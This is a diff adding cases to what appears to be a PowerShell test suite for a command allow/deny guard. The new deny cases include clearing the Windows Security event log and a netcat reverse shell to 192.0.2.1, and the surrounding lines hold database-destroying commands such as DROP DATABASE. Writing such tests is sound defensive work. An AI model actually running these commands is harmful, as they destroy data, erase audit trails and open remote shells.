@@ -73,6 +73,17 @@ $cases = @(
   @{ cmd = 'az group delete -n rg --yes';       expect = 'deny' },
   @{ cmd = 'terraform plan';                    expect = 'allow' },
   @{ cmd = 'aws s3 ls';                         expect = 'allow' },
+  # ---- 2026-12-05：系统服务 / 取证 / 进程 / 发布 / 取回执行 ----
+  @{ cmd = 'sc delete MyService';              expect = 'deny' },
+  @{ cmd = 'systemctl disable nginx';          expect = 'deny' },
+  @{ cmd = 'wevtutil cl Security';             expect = 'deny' },
+  @{ cmd = 'killall -9 node';                  expect = 'deny' },
+  @{ cmd = 'npm publish';                      expect = 'deny' },
+  @{ cmd = 'nc -e cmd.exe 192.0.2.1 4444';     expect = 'deny' },
+  @{ cmd = 'sc query MyService';               expect = 'allow' },
+  @{ cmd = 'systemctl status nginx';           expect = 'allow' },
+  @{ cmd = 'wevtutil qe Security /c:1';        expect = 'allow' },
+  @{ cmd = 'npm view react version';           expect = 'allow' },
   # ---- B1（2026-12-04）：数据库破坏 + 容器编排 ----
   @{ cmd = 'mysql -e "DROP DATABASE prod"';      expect = 'deny' },
   @{ cmd = 'psql -c "TRUNCATE users CASCADE"';   expect = 'deny' },
